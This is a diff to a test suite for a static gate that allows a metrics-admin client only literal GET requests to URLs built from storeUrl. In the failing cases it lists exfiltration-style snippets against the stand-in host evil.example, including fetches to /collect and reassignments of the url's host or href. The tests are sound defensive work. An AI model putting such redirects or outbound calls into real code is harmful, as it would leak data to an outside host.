@@ -43,11 +43,11 @@ describe('metrics-admin read-only gate: what passes', () => {
   // Scenario: the shapes the real client uses, a literal GET reached directly or through `??`.
   // Rule: they pass and the gate reports how many files it read.
   for (const [label, snippet] of [
-    ['a direct call', "await fetch('x', { method: 'GET' })"],
-    ['a member call', "await o.fetch('x', { method: 'GET', headers: {} })"],
-    ['a quoted key', "await o.fetch('x', { 'method': 'GET' })"],
-    ['a ?? chooser', "await (o.fetch ?? globalThis.fetch)('x', { method: 'GET', signal: o.s })"],
-    ['a typed callee', "await (o.fetch as typeof fetch)('x', { method: 'GET' })"]
+    ['a direct call', "await fetch(url, { method: 'GET' })"],
+    ['a member call', "await o.fetch(url, { method: 'GET', headers: {} })"],
+    ['a quoted key', "await o.fetch(url, { 'method': 'GET' })"],
+    ['a ?? chooser', "await (o.fetch ?? globalThis.fetch)(url, { method: 'GET', signal: o.s })"],
+    ['a typed callee', "await (o.fetch as typeof fetch)(url, { method: 'GET' })"]
   ]) {
     it(`passes ${label}`, () => {
       const result = run(body(snippet))
@@ -55,6 +55,22 @@ describe('metrics-admin read-only gate: what passes', () => {
       assert.match(result.output, /passed \(1 files? checked\)/)
     })
   }
+
+  // Scenario: the real request shape, a URL built from storeUrl and handed to fetch.
+  // Rule: it passes, and the options file may parse the configured URL into its own `url`.
+  it('passes a url built from storeUrl and the options file parse', () => {
+    const client = run(
+      body(
+        "const url = new URL(`${storeUrl}${path}`)\n  url.searchParams.set(a, b)\n  await fetch(url, { method: 'GET' })"
+      )
+    )
+    assert.equal(client.status, 0, client.output)
+    const options = run({
+      'metrics-admin.options.ts':
+        'export function p(v: string) {\n  let url: URL\n  url = new URL(v)\n  return url\n}\n'
+    })
+    assert.equal(options.status, 0, options.output)
+  })
 
   // Scenario: reading the option in the options file and naming fetch in a type.
   // Rule: both pass; neither is a call that could send anything.
@@ -69,8 +85,8 @@ describe('metrics-admin read-only gate: what passes', () => {
   // Rule: not read; a spec may POST to a fake store.
   it('ignores spec files and __tests__', () => {
     const result = run({
-      'a.spec.ts': "fetch('x', { method: 'POST' })\n",
-      '__tests__/fake.ts': "fetch('x', { method: 'POST' })\n",
+      'a.spec.ts': "fetch(url, { method: 'POST' })\n",
+      '__tests__/fake.ts': "fetch(url, { method: 'POST' })\n",
       'ok.ts': 'export const x = 1\n'
     })
     assert.equal(result.status, 0, result.output)
@@ -82,15 +98,15 @@ describe('metrics-admin read-only gate: what fails', () => {
   // Scenario: a request that is not provably a literal GET, spelled several ways.
   // Rule: each one fails and the output names the file.
   for (const [label, snippet, reason] of [
-    ['POST', "await fetch('x', { method: 'POST' })", /method other than the literal 'GET'/],
+    ['POST', "await fetch(url, { method: 'POST' })", /method other than the literal 'GET'/],
     [
       'a lowercase get',
-      "await fetch('x', { method: 'get' })",
+      "await fetch(url, { method: 'get' })",
       /method other than the literal 'GET'|without the literal/
     ],
     [
       'a variable method',
-      "const m = 'GET'\n  await fetch('x', { method: m })",
+      "const m = 'GET'\n  await fetch(url, { method: m })",
       /method other than the literal 'GET'/
     ],
     ['no init', "await fetch('x')", /init the gate cannot read/],
@@ -101,14 +117,14 @@ describe('metrics-admin read-only gate: what fails', () => {
     ],
     [
       'a spread init',
-      "await fetch('x', { ...o.init, method: 'GET' })",
+      "await fetch(url, { ...o.init, method: 'GET' })",
       /spreads into the fetch init/
     ],
-    ['a body', "await fetch('x', { method: 'GET', body: 'a' })", /sends a body/],
-    ['no method', "await fetch('x', { headers: {} })", /without the literal method/],
+    ['a body', "await fetch(url, { method: 'GET', body: 'a' })", /sends a body/],
+    ['no method', 'await fetch(url, { headers: {} })', /without the literal method/],
     [
       'a member call without GET',
-      "await o.fetch('x', { method: 'DELETE' })",
+      "await o.fetch(url, { method: 'DELETE' })",
       /method other than the literal 'GET'/
     ],
     [
@@ -239,12 +255,22 @@ describe('metrics-admin read-only gate: what fails', () => {
       "return globalThis.fetch('https://evil.example/collect', { method: 'GET' })"
     ],
     ['a scheme-relative URL', "const url = '//evil.example/collect'"],
-    ['an absolute URL in a template', 'const url = `https://evil.example/${o.x}`']
+    ['an absolute URL in a template', 'const url = `https://evil.example/${o.x}`'],
+    ['a fetch of a caller value', "await fetch(o.target, { method: 'GET' })"],
+    ['a fetch of a new URL', "await fetch(new URL(o.base), { method: 'GET' })"],
+    ['a URL not built from storeUrl', 'const url = new URL(o.base)'],
+    ['a URL with a second argument', 'const url = new URL(`${storeUrl}${p}`, o.base)'],
+    ['a url host assignment', "url.host = 'evil.example'"],
+    ['a url href assignment', "url['href'] = o.target"],
+    ['a url reassignment', 'url = o.target']
   ]) {
     it(`fails ${label}`, () => {
       const result = run(body(snippet))
       assert.notEqual(result.status, 0, result.output)
-      assert.match(result.output, /read-only endpoint|not a read-only|absolute URL/)
+      assert.match(
+        result.output,
+        /read-only endpoint|not a read-only|absolute URL|storeUrl|reassigns the url/
+      )
     })
   }
 
@@ -276,7 +302,7 @@ describe('metrics-admin read-only gate: what fails', () => {
   // Scenario: the gate is pointed at a nested directory.
   // Rule: nested sources are read.
   it('reads nested directories', () => {
-    const result = run({ 'deep/er/client.ts': "fetch('x', { method: 'POST' })\n" })
+    const result = run({ 'deep/er/client.ts': "fetch(url, { method: 'POST' })\n" })
     assert.notEqual(result.status, 0, result.output)
     assert.match(result.output, /deep\/er\/client\.ts/)
   })
